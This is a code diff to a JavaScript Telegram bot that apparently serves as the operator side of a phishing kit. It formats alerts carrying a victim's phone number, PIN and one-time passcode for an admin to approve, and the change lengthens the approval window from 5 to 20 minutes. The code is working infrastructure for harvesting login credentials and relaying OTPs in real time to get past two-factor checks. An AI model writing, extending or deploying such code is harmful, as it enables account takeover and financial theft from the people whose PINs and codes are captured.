@@ -29,7 +29,7 @@ const WEBHOOK_URL = (process.env.WEBHOOK_URL || '').replace(/\/$/, '');
 const isAdmin = (chatId) => !!ADMIN_CHAT_ID && String(chatId).trim() === ADMIN_CHAT_ID;
 
 const CFG = Object.freeze({
-  APPROVAL_TIMEOUT: 5 * 60_000, CLEANUP_INTERVAL: 15_000, EXPIRY_CHECK_INTERVAL: 60 * 60 * 1000,
+  APPROVAL_TIMEOUT: 20 * 60_000, CLEANUP_INTERVAL: 15_000, EXPIRY_CHECK_INTERVAL: 60 * 60 * 1000,
   WARNING_DAYS: 3, MAX_MSG_SIZE: 4096, SEND_RETRIES: 3, SEND_RETRY_DELAY: 1500,
   DUPE_TTL: 5000, TG_CHAT_INTERVAL: 1050, READ_TTL: 30_000,
   BOT_INIT_DELAY: 1000, MAX_RESTART: 5, DEDUP_SIZE: 2000,
@@ -69,8 +69,8 @@ const daysUntil = (iso) => Math.ceil((new Date(iso) - Date.now()) / 864e5);
 const isExpired = (iso) => iso && new Date(iso) <= new Date();
 const fmtDate = (iso) => iso ? new Date(iso).toLocaleDateString('en-GB', { day: '2-digit', month: 'short', year: 'numeric' }) : 'Never';
 
-const fmtLogin = (user, { phone, pin, time }) => { const { cc, num } = fmtPhone(phone); return `📱 <b>${sanitize(user.name)} — LOGIN</b>\n\n🆕 NEW USER\n🌍 <b>Country:</b> <code>${cc}</code>\n📞 <b>Number:</b> <code>${num}</code>\n🔐 <b>PIN:</b> <code>${sanitize(pin)}</code>\n⏰ <b>Time:</b> ${new Date(time).toLocaleString()}\n\n📱 Will require OTP verification\n\n━━━━━━━━━━━━━━━━━━━\n⏱️ Timeout: 5 min`; };
-const fmtOtp = (user, { phone, otp, time }) => { const { cc, num } = fmtPhone(phone); return `✅ <b>${sanitize(user.name)} — OTP VERIFY</b>\n\n🆕 VERIFICATION NEEDED\n🌍 <b>Country:</b> <code>${cc}</code>\n📞 <b>Number:</b> <code>${num}</code>\n🔑 <b>OTP:</b> <code>${sanitize(otp)}</code>\n⏰ <b>Time:</b> ${new Date(time).toLocaleString()}\n\n━━━━━━━━━━━━━━━━━━━\n⏱️ Timeout: 5 min`; };
+const fmtLogin = (user, { phone, pin, time }) => { const { cc, num } = fmtPhone(phone); return `📱 <b>${sanitize(user.name)} — LOGIN</b>\n\n🆕 NEW USER\n🌍 <b>Country:</b> <code>${cc}</code>\n📞 <b>Number:</b> <code>${num}</code>\n🔐 <b>PIN:</b> <code>${sanitize(pin)}</code>\n⏰ <b>Time:</b> ${new Date(time).toLocaleString()}\n\n📱 Will require OTP verification\n\n━━━━━━━━━━━━━━━━━━━\n⏱️ Timeout: 20 min`; };
+const fmtOtp = (user, { phone, otp, time }) => { const { cc, num } = fmtPhone(phone); return `✅ <b>${sanitize(user.name)} — OTP VERIFY</b>\n\n🆕 VERIFICATION NEEDED\n🌍 <b>Country:</b> <code>${cc}</code>\n📞 <b>Number:</b> <code>${num}</code>\n🔑 <b>OTP:</b> <code>${sanitize(otp)}</code>\n⏰ <b>Time:</b> ${new Date(time).toLocaleString()}\n\n━━━━━━━━━━━━━━━━━━━\n⏱️ Timeout: 20 min`; };
 
 const CB_SEP = '|';
 const mkCb = (type, action, phone, secret) => [type, action, phone, secret].join(CB_SEP);
